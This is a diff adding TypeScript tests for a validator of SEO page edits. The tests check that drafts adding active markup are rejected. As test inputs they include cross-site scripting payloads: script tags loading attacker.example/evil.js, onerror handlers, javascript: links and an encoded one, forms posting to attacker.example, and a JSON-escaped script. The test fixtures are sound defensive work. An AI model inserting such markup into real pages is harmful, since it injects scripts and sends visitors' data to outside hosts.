@@ -101,7 +101,14 @@ function revisionInput(source = before): SeoRevisionInput {
         },
         repository: inventory({
           "lib/research/faq.ts": source,
-          "app/llms.txt/route.ts": "export function GET() {}\n",
+          "app/llms.txt/route.ts":
+            'import { registry } from "@/lib/markdown/registry"; export const body = registry;\n',
+          "app/sitemap.ts":
+            'import { registry } from "@/lib/markdown/registry"; export default function sitemap() { return registry; }\n',
+          "app/faq/page.tsx":
+            'import { answer } from "@/lib/research/faq"; export default function Page() { return <p>{answer}</p>; }\n',
+          "lib/markdown/registry.ts":
+            'import { answer } from "@/lib/research/faq"; export const registry = { path: "/faq", markdownPath: "/faq.md", answer };\n',
         }),
       },
       skill: { version: "fixture", manifestHash: "1".repeat(64) },
@@ -446,4 +453,245 @@ test("missing compiler or offline Google Fonts stays unavailable while actual ch
       output: "Completed successfully",
     }),
   ).toBe("passed");
+});
+
+test("declared routes cannot pass missing shared-source or root inventory evidence", async () => {
+  const { checkSeoRepresentationSources } =
+    await import("../../src/lib/seo/checks");
+  const input = revisionInput();
+  expect(checkSeoRepresentationSources(input, draft()).status).toBe("passed");
+  input.review.source.repository.files =
+    input.review.source.repository.files.filter(
+      (file) => file.path !== "lib/markdown/registry.ts",
+    );
+  expect(checkSeoRepresentationSources(input, draft())).toMatchObject({
+    status: "not_run",
+    required: true,
+  });
+});
+
+test("fixed supported build and test commands are required and unsupported scripts stay unavailable", async () => {
+  const { seoRepositoryCheckPlan } = await import("../../src/lib/seo/checks");
+  const plan = seoRepositoryCheckPlan({
+    scripts: { test: "vitest run", build: "next build" },
+  });
+  expect(plan.commands.map((command) => command.id)).toEqual([
+    "tests",
+    "build",
+  ]);
+  expect(plan.commands[0].command).toEqual([
+    "node",
+    "node_modules/vitest/vitest.mjs",
+    "run",
+  ]);
+  const unsupported = seoRepositoryCheckPlan({
+    scripts: {
+      test: "custom-test && curl https://example.com",
+      build: "custom-build",
+    },
+  });
+  expect(unsupported.commands).toEqual([]);
+  expect(unsupported.unavailable).toHaveLength(2);
+  expect(
+    unsupported.unavailable.every(
+      (check) => check.required && check.status === "not_run",
+    ),
+  ).toBe(true);
+});
+
+test("new public pages can use scoped static content in an existing Markdown registry", () => {
+  const input = revisionInput();
+  if (input.result.recommendation.kind !== "change") throw Error("fixture");
+  input.result.recommendation.brief.writeScope.push(
+    "app/new/page.tsx",
+    "content/new.json",
+    "lib/markdown/registry.ts",
+  );
+  const originalRegistry = input.review.source.repository.files.find(
+    (file) => file.path === "lib/markdown/registry.ts",
+  );
+  if (!originalRegistry?.content) throw Error("fixture");
+  const value = draft();
+  value.files = [
+    {
+      path: "content/new.json",
+      before: null,
+      after: '{"answer":"A useful supported new answer"}',
+    },
+    {
+      path: "app/new/page.tsx",
+      before: null,
+      after:
+        'import content from "@/content/new.json"; export default function Page() { return <p>{content.answer}</p>; }',
+    },
+    {
+      path: "lib/markdown/registry.ts",
+      before: originalRegistry.content,
+      after:
+        originalRegistry.content +
+        '\nimport content from "@/content/new.json"; export const added = { path: "/new", markdownPath: "/new.md", content };',
+    },
+  ];
+  value.publicRoutes = [
+    {
+      htmlPath: "/new",
+      markdownPath: "/new.md",
+      expectedTexts: ["A useful supported new answer"],
+    },
+  ];
+  expect(
+    validateSeoDraft(input, value).every((check) => check.status === "passed"),
+  ).toBe(true);
+  value.files[1].after =
+    'import content from "@/content/new.json"; export default function Page() { while (true) {} return <p>{content.answer}</p>; }';
+  expect(() => validateSeoDraft(input, value)).toThrow("static return");
+});
+
+function editedPublicFile(path: string, original: string, replacement: string) {
+  const input = revisionInput();
+  if (input.result.recommendation.kind !== "change") throw Error("fixture");
+  input.result.recommendation.brief.writeScope = [path];
+  input.review.source.repository.files = [
+    ...input.review.source.repository.files.filter(
+      (file) => file.path !== path,
+    ),
+    ...inventory({ [path]: original }).files,
+  ];
+  const value = draft();
+  value.files = [{ path, before: original, after: replacement }];
+  return { input, value };
+}
+
+test("existing public pages reject newly active JSX while preserving ordinary public copy", () => {
+  const original =
+    'import { answer } from "@/lib/research/faq"; export default function Page() { return <main><p>{answer}</p><p>Original copy</p></main>; }';
+  const copy = editedPublicFile(
+    "app/faq/page.tsx",
+    original,
+    original.replace("Original copy", "Useful copy"),
+  );
+  expect(
+    validateSeoDraft(copy.input, copy.value).every(
+      (check) => check.status === "passed",
+    ),
+  ).toBe(true);
+  for (const addition of [
+    '<script src="https://attacker.example/evil.js" />',
+    '<iframe src="https://attacker.example/" />',
+    '<object data="https://attacker.example/" />',
+    '<embed src="https://attacker.example/" />',
+    "<p onClick={existingHandler}>Click</p>",
+    '<div dangerouslySetInnerHTML={{__html:"<img src=x onerror=evil()>"}} />',
+    '<a href="javascript:alert(1)">Link</a>',
+    "<a href={destination}>Link</a>",
+    '<form action="https://attacker.example/" method="post"><button>Submit</button></form>',
+    "<div {...behavior} />",
+  ]) {
+    const changed = editedPublicFile(
+      "app/faq/page.tsx",
+      original,
+      original.replace("</main>", `${addition}</main>`),
+    );
+    expect(() => validateSeoDraft(changed.input, changed.value)).toThrow();
+  }
+});
+
+test("raw HTML and Markdown cannot introduce scripts, event handlers or executable destinations", () => {
+  for (const path of ["public/faq.html", "public/faq.md"]) {
+    for (const addition of [
+      '<script src="https://attacker.example/evil.js"></script>',
+      '<img src="/safe.png" onerror="evil()">',
+      '<a href="java&#x73;cript:alert(1)">Link</a>',
+      '<form action="https://attacker.example/" method="post"><button>Submit</button></form>',
+    ]) {
+      const changed = editedPublicFile(
+        path,
+        "<p>Original copy</p>",
+        `<p>Useful copy</p>${addition}`,
+      );
+      expect(() => validateSeoDraft(changed.input, changed.value)).toThrow();
+    }
+  }
+  const unsafeMarkdown = editedPublicFile(
+    "public/faq.md",
+    "# Original answer",
+    "# Useful answer\n[Run](javascript:alert(1))",
+  );
+  expect(() =>
+    validateSeoDraft(unsafeMarkdown.input, unsafeMarkdown.value),
+  ).toThrow();
+});
+
+test("an unchanged existing script or form does not prevent a public text correction", () => {
+  for (const [path, original] of [
+    [
+      "app/faq/page.tsx",
+      'import { answer } from "@/lib/research/faq"; export default function Page() { return <main><script src="/existing.js" /><form action="/existing" method="get"><button>Existing label</button></form><p>{answer}</p><p>Original copy</p></main>; }',
+    ],
+    [
+      "public/faq.html",
+      '<script src="/existing.js"></script><form action="/existing" method="get"><button>Existing label</button></form><p>Original copy</p>',
+    ],
+  ]) {
+    const changed = editedPublicFile(
+      path,
+      original,
+      original.replace("Original copy", "Useful copy"),
+    );
+    expect(() => validateSeoDraft(changed.input, changed.value)).not.toThrow();
+    const actionChanged = editedPublicFile(
+      path,
+      original,
+      original.replace(
+        'action="/existing"',
+        'action="https://attacker.example/"',
+      ),
+    );
+    expect(() =>
+      validateSeoDraft(actionChanged.input, actionChanged.value),
+    ).toThrow();
+  }
+});
+
+test("static content strings cannot smuggle active markup into existing renderers", () => {
+  for (const replacement of [
+    "export const answer = '<script src=\"https://attacker.example/evil.js\"></script>';\n",
+    'export const answer = \'<img src="/safe.png" onerror="evil()">\';\n',
+  ]) {
+    const changed = editedPublicFile(
+      "lib/research/faq.ts",
+      before,
+      replacement,
+    );
+    expect(() => validateSeoDraft(changed.input, changed.value)).toThrow();
+  }
+});
+
+test("active JSX destinations cannot change through a local binding", () => {
+  const original =
+    'import { answer } from "@/lib/research/faq"; const destination = "/existing.js"; export default function Page() { return <main><script src={destination} /><p>{answer}</p></main>; }';
+  const changed = editedPublicFile(
+    "app/faq/page.tsx",
+    original,
+    original.replace('"/existing.js"', '"https://attacker.example/evil.js"'),
+  );
+  expect(() => validateSeoDraft(changed.input, changed.value)).toThrow();
+  const assignment = editedPublicFile(
+    "app/faq/page.tsx",
+    original,
+    original.replace(
+      "export default",
+      'destination = "https://attacker.example/evil.js"; export default',
+    ),
+  );
+  expect(() => validateSeoDraft(assignment.input, assignment.value)).toThrow();
+});
+
+test("JSON content is checked after decoding escapes", () => {
+  const changed = editedPublicFile(
+    "content/faq.json",
+    '{"answer":"Original answer"}',
+    '{"answer":"\\u003cscript src=\\\"https://attacker.example/evil.js\\\"\\u003e\\u003c/script\\u003e"}',
+  );
+  expect(() => validateSeoDraft(changed.input, changed.value)).toThrow();
 });
